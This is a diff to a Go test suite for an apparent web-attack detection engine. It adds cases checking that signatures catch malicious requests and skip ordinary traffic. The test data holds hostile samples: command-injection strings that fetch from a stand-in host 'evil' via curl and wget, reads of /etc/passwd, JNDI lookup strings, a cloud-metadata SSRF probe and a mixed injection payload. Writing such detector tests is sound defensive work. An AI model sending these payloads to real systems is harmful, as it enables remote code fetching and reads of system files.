@@ -42,6 +42,9 @@ func TestSignaturesMatchAttacks(t *testing.T) {
 		{"path_traversal", func(e *Event) { e.URI = "/static/../../etc/passwd" }},
 		{"path_traversal", func(e *Event) { e.Query = "file=..%2f..%2fetc%2fpasswd" }},
 		{"command_injection", func(e *Event) { e.Query = "host=1.1.1.1;cat /etc/hosts" }},
+		{"command_injection", func(e *Event) { e.Query = "host=1.1.1.1%3Bid" }},
+		{"command_injection", func(e *Event) { e.Query = "x=a%20%26%26%20curl%20http://evil/x" }},
+		{"command_injection", func(e *Event) { e.Query = "x=%zz|wget+-q+evil" }},
 		{"jndi", func(e *Event) { e.UserAgent = "${jndi:ldap://evil/a}" }},
 		{"jndi", func(e *Event) { e.RequestHeaders["x-api-version"] = "${${lower:j}ndi:rmi://x}" }},
 		{"ssrf", func(e *Event) { e.Query = "url=http://169.254.169.254/latest/meta-data" }},
@@ -72,6 +75,10 @@ func TestSignaturesIgnoreOrdinaryTraffic(t *testing.T) {
 		func(e *Event) { e.URI = "/assets/app.min.js"; e.Referer = "https://example.com/?a=1" },
 		func(e *Event) { e.Body = `{"name":"O'Brien","note":"and 1 more"}` },
 		func(e *Event) { e.RequestHeaders["cookie"] = "session=YWJjZA==; lang=en" },
+		func(e *Event) { e.Query = "page=1&id=5" },
+		func(e *Event) { e.Query = "s=x&cat=3&id=" },
+		func(e *Event) { e.RequestHeaders["cookie"] = "lang=en; id=123; cat=7" },
+		func(e *Event) { e.UserAgent = "Mozilla/5.0 (Linux; U; Android 8.1.0; id-ID; CPH1803)" },
 	} {
 		if got := d.Inspect(request(mod)).Findings; len(got) != 0 {
 			t.Errorf("false positive %q for %+v", rules(got), request(mod))
@@ -244,6 +251,27 @@ func TestOrdinaryTrafficDoesNotScore(t *testing.T) {
 		if res := d.Inspect(ev); res.Score != 0 {
 			t.Fatalf("PROPFIND answered %d scores %v", status, res.Score)
 		}
+	}
+	// Being asked to sign in is no failed login, nor is a deny list.
+	for i := range Thresholds.AuthFailures * 2 {
+		at := t0.Add(time.Duration(i) * time.Second / 2)
+		for _, ev := range []*Event{
+			request(func(e *Event) { e.RemoteAddr, e.Status, e.Time = "203.0.113.14", 401, at }),
+			request(func(e *Event) { e.RemoteAddr, e.Status, e.Time = "203.0.113.14", 403, at }),
+			// Anybody can send UDP in the name of somebody else.
+			request(func(e *Event) { e.RemoteAddr, e.Transport, e.URI, e.Time = "203.0.113.14", "UDP", "/.env", at }),
+		} {
+			if res := d.Inspect(ev); res.Score != 0 {
+				t.Fatalf("%d scores %v with %q", ev.Status, res.Score, rules(res.Findings))
+			}
+		}
+	}
+	// One request counts once, whatever it matches.
+	many := request(func(e *Event) {
+		e.RemoteAddr, e.Query = "203.0.113.15", "a=${jndi:x}&b=;cat /etc/passwd&c='or 1=1&d=<script"
+	})
+	if res := d.Inspect(many); len(res.Findings) < 3 || res.Score != SeverityCritical.Weight() {
+		t.Fatalf("one request scores %v with %q", res.Score, rules(res.Findings))
 	}
 	trace := request(func(e *Event) { e.RemoteAddr, e.Method, e.Status = "203.0.113.13", "TRACE", 405 })
 	if res := d.Inspect(trace); res.Score != SeverityLow.Weight() {
